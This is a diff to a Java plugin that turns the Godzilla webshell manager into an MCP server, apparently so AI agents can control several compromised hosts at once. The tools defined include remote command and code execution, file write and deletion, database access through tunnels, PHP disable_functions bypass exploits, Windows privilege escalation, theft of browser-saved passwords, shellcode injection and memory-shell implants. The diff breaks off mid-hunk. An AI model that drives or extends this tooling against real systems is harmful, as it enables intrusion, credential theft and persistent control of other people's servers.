@@ -56,15 +56,15 @@ public class GodzillaMcpServerPlugin implements Plugin {
 
     // 核心：无状态载荷连接池，支持 AI 并发控制多台靶机
     private static final ConcurrentHashMap<String, Payload> payloadCache = new ConcurrentHashMap<>();
-    // v1.3.0: 会话凭据缓存（url -> {password, secretKey, payload, cryption}），缓存失效时无需数据库即可原位重建
-    private static final ConcurrentHashMap<String, String[]> sessionCreds = new ConcurrentHashMap<>();
+    // 完整原生连接配置缓存：会话失效时无需数据库即可原位重建，代理/编码等配置不丢失
+    private static final ConcurrentHashMap<String, ShellEntity> sessionConfigs = new ConcurrentHashMap<>();
     // === 全局状态 ===
     private static boolean isServerRunning = false;
     private static HttpServer mcpServer = null;
 
     private static final String PROTOCOL_VERSION = "2024-11-05";
     private static final String SERVER_NAME = "godzilla-mcp";
-    private static final String SERVER_VERSION = "1.4.0";
+    private static final String SERVER_VERSION = "1.4.1";
     private static final SimpleDateFormat LOG_DATE_FMT = new SimpleDateFormat("yyyy-MM-dd HH:mm:ss");
     private static PrintWriter logWriter = null;
 
@@ -297,7 +297,9 @@ public class GodzillaMcpServerPlugin implements Plugin {
             mcpServer = null;
         }
         isServerRunning = false;
+        McpHandler.terminateLocalRealCmdSessions(null);
         payloadCache.clear();
+        sessionConfigs.clear();
         if (logWriter != null) {
             logWriter.close();
             logWriter = null;
@@ -580,17 +582,17 @@ public class GodzillaMcpServerPlugin implements Plugin {
                     buildSchema()));
 
             tools.add(buildToolDef("add_shell",
-                    "向哥斯拉数据库添加一个新的 Webshell 连接",
-                    buildSchema(
+                    "向哥斯拉数据库添加一个新的 Webshell 连接（支持原生编码、请求、代理、备注与分组配置）",
+                    buildSchemaEx(new String[][]{
                             strProp("url", "Webshell 的完整 URL 地址"),
                             strProp("password", "连接密码"),
                             strProp("secretKey", "加密密钥"),
                             strProp("payload", "Payload 类型，如 JavaDynamicPayload、PhpDynamicPayload"),
                             strProp("cryption", "加密方式，如 JAVA_AES_BASE64、PHP_XOR_BASE64")
-                    )));
+                    }, advancedShellProps())));
 
             tools.add(buildToolDef("get_env_config",
-                    "获取当前支持的 Payload 与加密方式列表（实时读取哥斯拉核心注册表）",
+                    "获取当前支持的 Payload、加密方式、编码与代理类型列表（实时读取哥斯拉核心注册表）",
                     buildSchema()));
 
             tools.add(buildToolDef("generate_shell",
@@ -608,18 +610,18 @@ public class GodzillaMcpServerPlugin implements Plugin {
             tools.add(buildToolDef("get_basics_info",
                     "获取目标靶机的基本系统信息（OS、主机名、用户、IP、环境变量等）",
                     buildSchema(
-                            strProp("targetUrl", "目标 Webshell 的 URL，必须已保存在数据库中")
+                            strProp("targetUrl", "目标 Webshell 的 URL")
                     )));
 
             tools.add(buildToolDef("exec_command",
-                    "在目标靶机上执行系统命令（Windows CMD / Linux Bash）",
+                    "在目标靶机上执行系统命令（Windows CMD / Linux Bash；返回 Base64）",
                     buildSchema(
                             strProp("targetUrl", "目标 Webshell 的 URL"),
                             strProp("command", "要执行的系统命令")
                     )));
 
             tools.add(buildToolDef("list_files",
-                    "列出目标靶机指定目录下的文件和子目录",
+                    "列出目标靶机指定目录下的文件和子目录（返回 Base64）",
                     buildSchema(
                             strProp("targetUrl", "目标 Webshell 的 URL"),
                             strProp("dirPath", "要列出的目录路径，如 / 或 C:\\")
@@ -641,24 +643,24 @@ public class GodzillaMcpServerPlugin implements Plugin {
                     )));
 
             tools.add(buildToolDef("exec_sql",
-                    "通过靶机隧道连接内网数据库并执行 SQL 查询",
-                    buildSchema(
+                    "通过靶机隧道连接内网数据库并执行 SQL 查询或更新",
+                    buildSchemaEx(new String[][]{
                             strProp("targetUrl", "目标 Webshell 的 URL"),
-                            strProp("dbType", "数据库类型：mysql、mssql、oracle、postgresql、sqlite"),
+                            strProp("dbType", "数据库类型：mysql、sqlserver、oracle、postgresql、sqlite"),
                             strProp("dbHost", "数据库主机地址"),
                             numProp("dbPort", "数据库端口"),
                             strProp("dbUser", "数据库用户名"),
                             strProp("dbPass", "数据库密码"),
-                            strProp("dbName", "数据库名称"),
                             strProp("execSql", "要执行的 SQL 语句")
-                    )));
+                    }, new String[][]{
+                            strProp("dbName", "当前数据库名称（写入 options.currentDb）"),
+                            strProp("dbCharset", "数据库编码（默认 UTF-8）"),
+                            strProp("execType", "select（默认）/ update")
+                    })));
 
-            tools.add(buildToolDef("connect_shell", "直接连接一个 Webshell（无需预先保存，可选 save=true 写入哥斯拉库）", buildSchemaEx(new String[][]{
+            tools.add(buildToolDef("connect_shell", "直接连接一个 Webshell（无需预先保存，支持原生连接配置，可选 save=true 写入哥斯拉库）", buildSchemaEx(new String[][]{
                     strProp("url", "Webshell URL"), strProp("password", "连接密码"), strProp("secretKey", "加密密钥")
-            }, new String[][]{
-                    strProp("payload", "Payload 类型，默认 JavaDynamicPayload"), strProp("cryption", "加密方式，默认 JAVA_AES_BASE64"),
-                    boolProp("save", "是否写入哥斯拉库（默认 false）")
-            })));
+            }, connectShellProps())));
             tools.add(buildToolDef("disconnect_shell", "断开（移除）已连接会话；不传 targetUrl 则断开全部", buildSchemaEx(new String[][]{},
                     new String[][]{ strProp("targetUrl", "目标 URL（可选）") })));
             tools.add(buildToolDef("list_sessions", "列出当前已缓存的连接会话", buildSchemaEx(new String[][]{}, null)));
@@ -678,26 +680,28 @@ public class GodzillaMcpServerPlugin implements Plugin {
             }, null)));
 
             tools.add(buildToolDef("current_user", "获取目标当前用户与工作目录", buildSchemaEx(new String[][]{ strProp("targetUrl", "目标 Webshell 的 URL") }, null)));
-            tools.add(buildToolDef("process_list", "列出目标系统进程（Linux: ps / Windows: tasklist）", buildSchemaEx(new String[][]{ strProp("targetUrl", "目标 Webshell 的 URL") }, null)));
-            tools.add(buildToolDef("network_info", "获取目标网络信息（IP、监听端口、连接等）", buildSchemaEx(new String[][]{ strProp("targetUrl", "目标 Webshell 的 URL") }, null)));
+            tools.add(buildToolDef("process_list", "列出目标系统进程（Linux: ps / Windows: tasklist；返回 Base64）", buildSchemaEx(new String[][]{ strProp("targetUrl", "目标 Webshell 的 URL") }, null)));
+            tools.add(buildToolDef("network_info", "获取目标网络信息（IP、监听端口、连接等；返回 Base64）", buildSchemaEx(new String[][]{ strProp("targetUrl", "目标 Webshell 的 URL") }, null)));
             tools.add(buildToolDef("screenshot", "对目标桌面截图（Java 载荷；无显示环境会返回错误）", buildSchemaEx(new String[][]{
                     strProp("targetUrl", "目标 Webshell 的 URL")
             }, new String[][]{ strProp("savePath", "本地保存路径（可选，不填则返回 base64）") })));
 
             tools.add(buildToolDef("exec_code", "在目标执行代码（PHP / ASP 载荷；PHP 要求目标 output_buffering>0，发行版 PHP 默认满足）", buildSchemaEx(new String[][]{
-                    strProp("targetUrl", "目标 Webshell 的 URL"), strProp("code", "PHP 代码（不含 <?php）")
+                    strProp("targetUrl", "目标 Webshell 的 URL"), strProp("code", "PHP / ASP 代码（PHP 不含 <?php）")
             }, null)));
 
             tools.add(buildToolDef("write_file", "写入（覆盖）目标文件内容", buildSchemaEx(new String[][]{
                     strProp("targetUrl", "目标 Webshell 的 URL"), strProp("path", "目标文件路径"), strProp("content", "文件内容（文本）")
-            }, null)));
+            }, new String[][]{
+                    strProp("encoding", "写入编码（默认 UTF-8，可选值同原生编码列表）")
+            })));
             tools.add(buildToolDef("download_file", "从目标下载文件到本地（自动分块，支持大文件）", buildSchemaEx(new String[][]{
                     strProp("targetUrl", "目标 Webshell 的 URL"), strProp("remotePath", "目标文件路径"), strProp("localPath", "本地保存路径")
             }, null)));
             tools.add(buildToolDef("delete_file", "删除目标文件/目录", buildSchemaEx(new String[][]{
                     strProp("targetUrl", "目标 Webshell 的 URL"), strProp("path", "目标路径")
             }, null)));
-            tools.add(buildToolDef("copy_file", "在目标上复制文件/目录", buildSchemaEx(new String[][]{
+            tools.add(buildToolDef("copy_file", "在目标上复制文件（目录支持取决于 Payload）", buildSchemaEx(new String[][]{
                     strProp("targetUrl", "目标 Webshell 的 URL"), strProp("src", "源路径"), strProp("dest", "目标路径")
             }, null)));
             tools.add(buildToolDef("move_file", "在目标上移动/重命名文件", buildSchemaEx(new String[][]{
@@ -721,12 +725,16 @@ public class GodzillaMcpServerPlugin implements Plugin {
             }, null)));
 
             tools.add(buildToolDef("list_databases", "通过 Webshell 隧道列出内网数据库名单", buildSchemaEx(new String[][]{
-                    strProp("host", "数据库主机")
+                    strProp("targetUrl", "目标 Webshell 的 URL"),
+                    strProp("dbType", "数据库类型: mysql/sqlserver/oracle/postgresql/sqlite"),
+                    strProp("host", "数据库主机"),
+                    numProp("port", "数据库端口（原生接口必填；SQLite 可传 0）"),
+                    strProp("username", "数据库用户名")
             }, new String[][]{
-                    strProp("targetUrl", "目标 Webshell 的 URL"), strProp("dbType", "数据库类型: mysql/mssql/oracle/postgresql（默认 mysql）"),
-                    numProp("port", "端口（默认 3306）"), strProp("username", "用户名（默认 root）"), strProp("password", "密码")
+                    strProp("password", "数据库密码（默认空）"),
+                    strProp("dbCharset", "数据库编码（默认 UTF-8）")
             })));
-            tools.add(buildToolDef("enum_database_conn", "枚举目标应用配置中的数据库连接信息（等效哥斯拉 ShellDriver 插件）", buildSchemaEx(new String[][]{
+            tools.add(buildToolDef("enum_database_conn", "枚举目标应用配置中的数据库连接信息（Java 载荷，等效哥斯拉 ShellDriver 插件）", buildSchemaEx(new String[][]{
                     strProp("targetUrl", "目标 Webshell 的 URL")
             }, null)));
 
@@ -772,8 +780,10 @@ public class GodzillaMcpServerPlugin implements Plugin {
                     strProp("targetUrl", "目标 Webshell 的 URL")
             }, null)));
             tools.add(buildToolDef("php_bypass_disable_functions", "绕过 disable_functions 执行命令（PHP 载荷专属）。mode=mem 内存绕过 / env LD_PRELOAD / fpm 攻击 PHP-FPM / amc Apache Mod CGI", buildSchemaEx(new String[][]{
-                    strProp("targetUrl", "目标 Webshell 的 URL"), strProp("mode", "mem / env / fpm / amc（默认 mem）"), strProp("cmd", "要执行的命令（默认 whoami）")
+                    strProp("targetUrl", "目标 Webshell 的 URL")
             }, new String[][]{
+                    strProp("mode", "mem（默认）/ env / fpm / amc"),
+                    strProp("cmd", "要执行的命令（默认 whoami）"),
                     strProp("payload", "mem 模式 payload 名（默认 php-filter-bypass）。Linux 可选: php-filter-bypass/disfunpoc/php-json-bypass/php7-backtrace-bypass/php7-gc-bypass/php7-SplDoublyLinkedList-uaf/procfs_bypass/php74-FFI-BUG/php5-imap_open/php7-FFI/PHP74-FFI-Serializable"),
                     strProp("tempPath", "临时文件目录（可选，默认目标当前目录）"),
                     strProp("fpmAddress", "fpm 模式的 FPM 地址，如 127.0.0.1:9000 或 unix:///run/php-fpm.sock")
@@ -782,7 +792,7 @@ public class GodzillaMcpServerPlugin implements Plugin {
                     strProp("targetUrl", "目标 Webshell 的 URL"), strProp("fpmAddress", "FPM 地址，如 127.0.0.1:9000 或 unix:///run/php-fpm.sock"),
                     strProp("scriptFile", "FPM 服务器上的脚本路径，如 /var/www/html/index.php"), strProp("code", "要执行的 PHP 代码（不含 <?php）")
             }, null)));
-            tools.add(buildToolDef("real_cmd", "虚拟终端-交互式命令执行（PHP/Java/C# 载荷）。action=start 开启会话返回 sessionId；action=write 发送输入（输出随响应返回）；action=read 轮询输出；action=stop 结束；action=list 列出会话", buildSchemaEx(new String[][]{
+            tools.add(buildToolDef("real_cmd", "虚拟终端-交互式命令执行（PHP/Java/C# 载荷，后台每 1000ms 保活并缓冲输出）。action=start 开启会话返回 sessionId；action=write 发送输入；action=read 消费本地缓冲输出；action=stop 结束；action=list 列出会话", buildSchemaEx(new String[][]{
                     strProp("action", "start / write / read / stop / list")
             }, new String[][]{
                     strProp("targetUrl", "目标 Webshell 的 URL（start 必填）"),
@@ -812,20 +822,24 @@ public class GodzillaMcpServerPlugin implements Plugin {
                     strProp("hex", "shellcode 十六进制串（与 filePath 二选一）"),
                     strProp("filePath", "shellcode 本地文件路径（与 hex 二选一）"),
                     strProp("command", "宿主进程命令行（可选，默认按位数自动选择 rundll32.exe）"),
-                    strProp("readWaitMs", "等待输出毫秒数（默认 6000）")
+                    strProp("readWaitMs", "等待输出毫秒数（原始 shellcode 默认 0，与官方一致）")
             })));
-            tools.add(buildToolDef("windows_privesc", "Windows 提权（C# 载荷）：variant=bad/sweet/efs/lemon，执行指定命令", buildSchemaEx(new String[][]{
-                    strProp("targetUrl", "目标 Webshell 的 URL"), strProp("variant", "bad / sweet / efs / lemon"), strProp("cmd", "要执行的命令（默认 whoami）")
+            tools.add(buildToolDef("windows_privesc", "Windows 提权（C# 载荷）：variant=bad/sweet/efs/lemon；bad/sweet/efs 可执行指定命令", buildSchemaEx(new String[][]{
+                    strProp("targetUrl", "目标 Webshell 的 URL")
             }, new String[][]{
+                    strProp("variant", "bad（默认）/ sweet / efs / lemon"),
+                    strProp("cmd", "bad/efs 默认 cmd /c whoami；sweet 默认 whoami；lemon 不使用"),
                     strProp("clsid", "sweet 模式 CLSID（可选，有默认值）")
             })));
             tools.add(buildToolDef("sharp_web", "读取目标浏览器保存的密码/凭据（C# 载荷，内存加载 SharpWeb）", buildSchemaEx(new String[][]{
                     strProp("targetUrl", "目标 Webshell 的 URL")
             }, null)));
             tools.add(buildToolDef("csharp_memory_shell", "C# 内存马（.NET/IIS）：action=add 注入 / bypass_route / bypass_precompiled", buildSchemaEx(new String[][]{
-                    strProp("targetUrl", "目标 Webshell 的 URL"), strProp("password", "内存马密码"), strProp("key", "内存马密钥")
+                    strProp("targetUrl", "目标 Webshell 的 URL")
             }, new String[][]{
-                    strProp("action", "add（默认）/ bypass_route / bypass_precompiled")
+                    strProp("action", "add（默认）/ bypass_route / bypass_precompiled"),
+                    strProp("password", "内存马密码（仅 action=add 必填）"),
+                    strProp("key", "内存马密钥（仅 action=add 必填）")
             })));
             result.add("tools", tools);
             return result;
@@ -840,8 +854,29 @@ public class GodzillaMcpServerPlugin implements Plugin {
             return new String[]{name, "number", desc};
         }
 
-        private String[] boolProp(String name, String desc) {
-            return new String[]{name, "boolean", desc};
+        private static String[][] advancedShellProps() {
+            return new String[][]{
+                    strProp("encoding", "编码：UTF-8/GBK/GB2312/BIG5/GB18030/ISO-8859-1/latin1/UTF16/ascii/cp850（默认 UTF-8）"),
+                    strProp("headers", "自定义请求头，每行一个 Header: value"),
+                    strProp("reqLeft", "请求体左侧追加数据（原生 Shell 请求配置）"),
+                    strProp("reqRight", "请求体右侧追加数据（原生 Shell 请求配置）"),
+                    numProp("connTimeout", "连接超时，毫秒（默认 60000）"),
+                    numProp("readTimeout", "读取超时，毫秒（默认 60000）"),
+                    strProp("proxyType", "代理类型：NO_PROXY/HTTP/SOCKS/GLOBAL_PROXY；SOCKS5 使用 SOCKS（默认 NO_PROXY）"),
+                    strProp("proxyHost", "代理主机（默认 127.0.0.1）"),
+                    numProp("proxyPort", "代理端口（默认 8888）"),
+                    strProp("remark", "备注"),
+                    strProp("groupId", "保存到数据库后的分组 ID")
+            };
+        }
+
+        private static String[][] connectShellProps() {
+            String[][] advanced = advancedShellProps();
+            String[][] props = java.util.Arrays.copyOf(advanced, advanced.length + 3);
+            props[advanced.length] = strProp("payload", "Payload 类型，默认 JavaDynamicPayload");
+            props[advanced.length + 1] = strProp("cryption", "加密方式，默认 JAVA_AES_BASE64");
+            props[advanced.length + 2] = new String[]{"save", "boolean", "是否写入哥斯拉库（默认 false）"};
+            return props;
         }
 
         private JsonObject buildSchemaEx(String[][] req, String[][] opt) {
@@ -1010,14 +1045,15 @@ public class GodzillaMcpServerPlugin implements Plugin {
             JsonArray resources = new JsonArray();
 
             Vector<Vector<String>> shells = Db.getAllShell();
-            for (Vector<String> row : shells) {
+            for (int i = 1; i < shells.size(); i++) {
+                Vector<String> row = shells.get(i);
                 if (row.size() >= 2) {
                     JsonObject resource = new JsonObject();
                     resource.addProperty("uri", "shell://" + row.get(0));
                     resource.addProperty("name", row.get(1));
                     resource.addProperty("mimeType", "application/json");
-                    if (row.size() >= 5) {
-                        resource.addProperty("description", "Payload: " + row.get(4));
+                    if (row.size() >= 3) {
+                        resource.addProperty("description", "Payload: " + row.get(2));
                     }
                     resources.add(resource);
                 }
@@ -1033,15 +1069,8 @@ public class GodzillaMcpServerPlugin implements Plugin {
             String targetUrl = requireParam(args, "targetUrl");
             log("[MCP] executeOnTarget: action=" + action + ", targetUrl=" + targetUrl);
 
-            try {
-                Payload payload = getOrInitPayload(targetUrl);
-                return doExecute(payload, action, extraParams);
-            } catch (Exception firstAttempt) {
-                log("[MCP] 首次执行失败，清缓存重试: " + stringifyError(firstAttempt));
-                payloadCache.remove(targetUrl);
-                Payload payload = getOrInitPayload(targetUrl);
-                return doExecute(payload, action, extraParams);
-            }
+            Payload payload = getOrInitPayload(targetUrl);
+            return doExecute(payload, action, extraParams);
         }
 
         private String doExecute(Payload payload, String action, String... extraParams) throws Exception {
@@ -1077,17 +1106,32 @@ public class GodzillaMcpServerPlugin implements Plugin {
         }
 
         private String executeSqlOnTarget(JsonObject args) throws Exception {
-            String targetUrl = requireParam(args, "targetUrl");
-            Payload payload = getOrInitPayload(targetUrl);
+            return executeSqlWithPayload(getOrInitPayload(requireParam(args, "targetUrl")), args);
+        }
 
+        private String executeSqlWithPayload(Payload payload, JsonObject args) throws Exception {
+            requireParam(args, "targetUrl");
+            String dbType = normalizeDbType(requireParam(args, "dbType"));
+            String execType = optString(args, "execType", "select").trim().toLowerCase();
+            if (!"select".equals(execType) && !"update".equals(execType)) {
+                throw new Exception("execType 仅支持 select/update");
+            }
+            String dbCharset = optString(args, "dbCharset", "UTF-8");
+            if (!java.util.Arrays.asList(payload.getAllDatabaseType()).contains(dbType)) {
+                throw new Exception("当前 Payload 不支持数据库类型: " + dbType);
+            }
+            java.util.Map<String, String> options = new java.util.HashMap<>();
+            options.put("dbCharset", dbCharset);
+            String dbName = optString(args, "dbName", "").trim();
+            if (!dbName.isEmpty()) options.put("currentDb", dbName);
             return payload.execSql(
-                    requireParam(args, "dbType"),
+                    dbType,
                     requireParam(args, "dbHost"),
                     args.get("dbPort").getAsInt(),
                     requireParam(args, "dbUser"),
                     requireParam(args, "dbPass"),
-                    args.has("dbName") ? requireParam(args, "dbName") : "",
-                    new java.util.HashMap<>(),
+                    execType,
+                    options,
                     requireParam(args, "execSql")
             );
         }
@@ -1145,13 +1189,14 @@ public class GodzillaMcpServerPlugin implements Plugin {
             Vector<Vector<String>> shells = Db.getAllShell();
             JsonArray shellArray = new JsonArray();
 
-            for (Vector<String> row : shells) {
+            for (int i = 1; i < shells.size(); i++) {
+                Vector<String> row = shells.get(i);
                 JsonObject obj = new JsonObject();
                 if (row.size() >= 2) {
                     obj.addProperty("id", row.get(0));
                     obj.addProperty("url", row.get(1));
-                    if (row.size() >= 5) {
-                        obj.addProperty("payload", row.get(4));
+                    if (row.size() >= 3) {
+                        obj.addProperty("payload", row.get(2));
                     }
                 }
                 JsonArray rawDataArray = new JsonArray();
@@ -1165,20 +1210,11 @@ public class GodzillaMcpServerPlugin implements Plugin {
         }
 
         private String addNewShell(JsonObject params) throws Exception {
-            ShellEntity newShell = new ShellEntity();
-            newShell.setUrl(params.get("url").getAsString());
-            newShell.setPassword(params.get("password").getAsString());
-            newShell.setSecretKey(params.get("secretKey").getAsString());
-            newShell.setPayload(params.get("payload").getAsString());
-            newShell.setCryption(params.get("cryption").getAsString());
-            newShell.setEncoding("UTF-8");
+            ShellEntity newShell = shellEntityFromParams(params, null, null);
 
             if (Db.addShell(newShell) > 0) {
-                sessionCreds.put(newShell.getUrl(), new String[]{
-                        params.get("password").getAsString(),
-                        params.get("secretKey").getAsString(),
-                        params.get("payload").getAsString(),
-                        params.get("cryption").getAsString()});
+                applyShellGroup(newShell, params);
+                sessionConfigs.put(newShell.getUrl(), copyShellConfig(newShell));
                 if (!Boolean.getBoolean("godzilla.mcp.headless")) {
                 SwingUtilities.invokeLater(() -> MainActivity.getFrame().refreshShellView());
             }
@@ -1257,6 +1293,10 @@ public class GodzillaMcpServerPlugin implements Plugin {
                 code = code.replace("<", "&lt;").replace(">", "&gt;");
             }
             String template = readRes("/shells/cryptions/JavaAes/template/shell." + suffix);
+            if (core.ApplicationContext.isGodMode()) {
+                globalCode = util.functions.stringToUnicode(globalCode);
+                code = util.functions.stringToUnicode(code);
+            }
             template = template.replace("{globalCode}", globalCode).replace("{code}", code);
             return template.getBytes(StandardCharsets.UTF_8);
         }
@@ -1303,8 +1343,12 @@ public class GodzillaMcpServerPlugin implements Plugin {
         private String getEnvConfig() {
             JsonObject result = new JsonObject();
             JsonArray payloads = new JsonArray();
+            JsonArray encodings = new JsonArray();
+            JsonArray proxies = new JsonArray();
             JsonObject cryptions = new JsonObject();
             try {
+                for (String encoding : core.ApplicationContext.getAllEncodingTypes()) encodings.add(encoding);
+                for (String proxy : core.ApplicationContext.getAllProxy()) proxies.add(proxy);
                 for (String p : core.ApplicationContext.getAllPayload()) {
                     payloads.add(p);
                     JsonArray arr = new JsonArray();
@@ -1318,6 +1362,8 @@ public class GodzillaMcpServerPlugin implements Plugin {
             }
             result.add("payloads", payloads);
             result.add("cryptions", cryptions);
+            result.add("encodings", encodings);
+            result.add("proxies", proxies);
             return result.toString();
         }
 
@@ -1343,26 +1389,82 @@ public class GodzillaMcpServerPlugin implements Plugin {
 
     private <T> T onTarget(JsonObject args, TargetOp<T> op) throws Exception {
         String url = requireParam(args, "targetUrl");
-        try {
-            return op.run(getOrInitPayload(url));
-        } catch (Exception first) {
-            log("[MCP] 首次执行失败，清缓存重试: " + McpHandler.stringifyError(first));
-            payloadCache.remove(url);
-            try {
-                return op.run(getOrInitPayload(url));
-            } catch (Exception second) {
-                log("[MCP] 重试仍失败: " + McpHandler.stringifyError(second));
-                if (second.getMessage() != null && second.getMessage().startsWith("Shell URL not found in database")) {
-                    throw first;
-                }
-                String msg = second.getMessage();
-                if (msg != null && msg.contains("sendHttpResponse") && msg.contains("null")) {
-                    throw new Exception("目标无响应或连接中断（目标可能崩溃、超时或网络不通），已重试仍失败", first);
-                }
-                second.addSuppressed(first);
-                throw second;
-            }
+        return op.run(getOrInitPayload(url));
+    }
+
+    private static ShellEntity shellEntityFromParams(JsonObject params, String defaultPayload,
+                                                      String defaultCryption) throws Exception {
+        ShellEntity shell = new ShellEntity();
+        shell.setUrl(requireParam(params, "url"));
+        shell.setPassword(requireParam(params, "password"));
+        shell.setSecretKey(requireParam(params, "secretKey"));
+        shell.setPayload(defaultPayload == null
+                ? requireParam(params, "payload") : optString(params, "payload", defaultPayload));
+        shell.setCryption(defaultCryption == null
+                ? requireParam(params, "cryption") : optString(params, "cryption", defaultCryption));
+        shell.setEncoding(optString(params, "encoding", "UTF-8"));
+        shell.setHeader(optString(params, "headers", ""));
+        shell.setReqLeft(optString(params, "reqLeft", ""));
+        shell.setReqRight(optString(params, "reqRight", ""));
+        shell.setConnTimeout(optInt(params, "connTimeout", 60000));
+        shell.setReadTimeout(optInt(params, "readTimeout", 60000));
+        shell.setProxyType(optString(params, "proxyType", "NO_PROXY"));
+        shell.setProxyHost(optString(params, "proxyHost", "127.0.0.1"));
+        shell.setProxyPort(optInt(params, "proxyPort", 8888));
+        shell.setRemark(optString(params, "remark", ""));
+        if (shell.getUrl().trim().isEmpty() || shell.getPassword().trim().isEmpty()
+                || shell.getSecretKey().trim().isEmpty() || shell.getPayload().trim().isEmpty()
+                || shell.getCryption().trim().isEmpty() || shell.getEncoding().trim().isEmpty()) {
+            throw new Exception("url/password/secretKey/payload/cryption/encoding 不能为空或纯空白");
         }
+        if (shell.getConnTimeout() <= 0 || shell.getReadTimeout() <= 0) {
+            throw new Exception("connTimeout/readTimeout 必须大于 0");
+        }
+        if (shell.getProxyPort() < 1 || shell.getProxyPort() > 65535) {
+            throw new Exception("proxyPort 必须在 1-65535 之间");
+        }
+        return shell;
+    }
+
+    private static ShellEntity copyShellConfig(ShellEntity source) {
+        ShellEntity copy = new ShellEntity(source.isUseCache());
+        copy.setId(source.getId());
+        copy.setUrl(source.getUrl());
+        copy.setPassword(source.getPassword());
+        copy.setSecretKey(source.getSecretKey());
+        copy.setPayload(source.getPayload());
+        copy.setCryption(source.getCryption());
+        copy.setEncoding(source.getEncoding());
+        copy.setHeader(source.getHeaderS());
+        copy.setReqLeft(source.getReqLeft());
+        copy.setReqRight(source.getReqRight());
+        copy.setConnTimeout(source.getConnTimeout());
+        copy.setReadTimeout(source.getReadTimeout());
+        copy.setProxyType(source.getProxyType());
+        copy.setProxyHost(source.getProxyHost());
+        copy.setProxyPort(source.getProxyPort());
+        copy.setRemark(source.getRemark());
+        return copy;
+    }
+
+    private static String decodeTargetResult(String url, byte[] data) {
+        if (data == null) return null;
+        ShellEntity config = sessionConfigs.get(url);
+        core.Encoding encoding = config != null
+                ? config.getEncodingModule() : core.Encoding.getEncoding("UTF-8");
+        return encoding.Decoding(data);
+    }
+
+    private static void applyShellGroup(ShellEntity shell, JsonObject params) {
+        String groupId = optString(params, "groupId", "");
+        if (!groupId.trim().isEmpty()) shell.setGroup(groupId);
+    }
+
+    private static String normalizeDbType(String raw) throws Exception {
+        String dbType = raw == null ? "" : raw.trim().toLowerCase();
+        if ("mysql".equals(dbType) || "sqlserver".equals(dbType) || "oracle".equals(dbType)
+                || "postgresql".equals(dbType) || "sqlite".equals(dbType)) return dbType;
+        throw new Exception("不支持的 dbType: " + raw + "（可选 mysql/sqlserver/oracle/postgresql/sqlite）");
     }
 
     private static String optString(JsonObject o, String k, String d) {
@@ -1413,42 +1515,61 @@ public class GodzillaMcpServerPlugin implements Plugin {
 
     // ---------- 会话管理 ----------
     private String connectShell(JsonObject a) throws Exception {
-        String url = requireParam(a, "url");
-        String password = requireParam(a, "password");
-        String secretKey = requireParam(a, "secretKey");
-        String payloadType = optString(a, "payload", "JavaDynamicPayload");
-        String cryption = optString(a, "cryption", "JAVA_AES_BASE64");
+        ShellEntity e = shellEntityFromParams(a, "JavaDynamicPayload", "JAVA_AES_BASE64");
+        String url = e.getUrl();
         boolean save = optBool(a, "save", false);
-        ShellEntity e = new ShellEntity();
-        e.setUrl(url);
-        e.setPassword(password);
-        e.setSecretKey(secretKey);
-        e.setPayload(payloadType);
-        e.setCryption(cryption);
-        e.setEncoding("UTF-8");
         if (!e.initShellOpertion()) throw new Exception("连接失败：请检查 URL / 密码 / 密钥 / Payload / 加密方式");
         payloadCache.put(url, e.getPayloadModule());
-        sessionCreds.put(url, new String[]{password, secretKey, payloadType, cryption});
         StringBuilder sb = new StringBuilder();
-        sb.append("✓ 连接成功\nURL: ").append(url).append("\nPayload: ").append(payloadType).append("\nCryption: ").append(cryption);
-        if (save) {
-            try { sb.append("\n库写入: ").append(Db.addShell(e) > 0 ? "成功" : "失败(可能已存在)"); }
-            catch (Throwable t) { sb.append("\n库写入异常: ").append(McpHandler.stringifyError(t)); }
+        sb.append("✓ 连接成功\nURL: ").append(url)
+                .append("\nPayload: ").append(e.getPayload())
+                .append("\nCryption: ").append(e.getCryption())
+                .append("\nEncoding: ").append(e.getEncoding())
+                .append("\nProxy: ").append(e.getProxyType());
+        if ("HTTP".equals(e.getProxyType()) || "SOCKS".equals(e.getProxyType())) {
+            sb.append(" (").append(e.getProxyHost()).append(":").append(e.getProxyPort()).append(")");
         }
+        if (save) {
+            try {
+                int inserted = Db.addShell(e);
+                if (inserted > 0) applyShellGroup(e, a);
+                sb.append("\n库写入: ").append(inserted > 0 ? "成功" : "失败(可能已存在)");
+            } catch (Throwable t) {
+                sb.append("\n库写入异常: ").append(McpHandler.stringifyError(t));
+            }
+        }
+        sessionConfigs.put(url, copyShellConfig(e));
         return sb.toString();
+    }
+
+    private boolean closePayload(Payload payload) {
+        if (payload == null) return true;
+        try {
+            return payload.close();
+        } catch (Throwable t) {
+            log("[MCP] Payload.close 异常: " + McpHandler.stringifyError(t));
+            return false;
+        }
     }
 
     private String disconnectShell(JsonObject a) {
         String url = optString(a, "targetUrl", null);
         if (url == null || url.isEmpty()) {
+            terminateLocalRealCmdSessions(null);
             int n = payloadCache.size();
+            int closeFailures = 0;
+            for (Payload payload : payloadCache.values()) {
+                if (!closePayload(payload)) closeFailures++;
+            }
             payloadCache.clear();
-            sessionCreds.clear();
-            return "✓ 已断开全部会话（" + n + " 个）";
+            sessionConfigs.clear();
+            return "✓ 已断开全部会话（" + n + " 个）" + (closeFailures > 0 ? "，关闭失败 " + closeFailures + " 个" : "");
         }
-        boolean removed = payloadCache.remove(url) != null;
-        sessionCreds.remove(url);
-        return removed ? "✓ 已断开: " + url : "未找到会话: " + url;
+        Payload removed = payloadCache.remove(url);
+        sessionConfigs.remove(url);
+        terminateLocalRealCmdSessions(url);
+        if (removed == null) return "未找到会话: " + url;
+        return closePayload(removed) ? "✓ 已断开并关闭: " + url : "✗ 本地会话已移除，但远程关闭失败: " + url;
     }
 
     private String listSessions() {
@@ -1457,6 +1578,15 @@ public class GodzillaMcpServerPlugin implements Plugin {
             JsonObject o = new JsonObject();
             o.addProperty("url", en.getKey());
             try { o.addProperty("payloadClass", en.getValue().getClass().getName()); } catch (Throwable t) { }
+            ShellEntity config = sessionConfigs.get(en.getKey());
+            if (config != null) {
+                o.addProperty("encoding", config.getEncoding());
+                o.addProperty("proxyType", config.getProxyType());
+                if ("HTTP".equals(config.getProxyType()) || "SOCKS".equals(config.getProxyType())) {
+                    o.addProperty("proxyHost", config.getProxyHost());
+                    o.addProperty("proxyPort", config.getProxyPort());
+                }
+            }
             arr.add(o);
         }
         return arr.toString();
@@ -1481,7 +1611,12 @@ public class GodzillaMcpServerPlugin implements Plugin {
         ShellEntity old = Db.getOneShell(id);
         if (old != null) url = old.getUrl();
         int r = Db.removeShell(id);
-        if (url != null) payloadCache.remove(url);
+        if (r > 0 && url != null) {
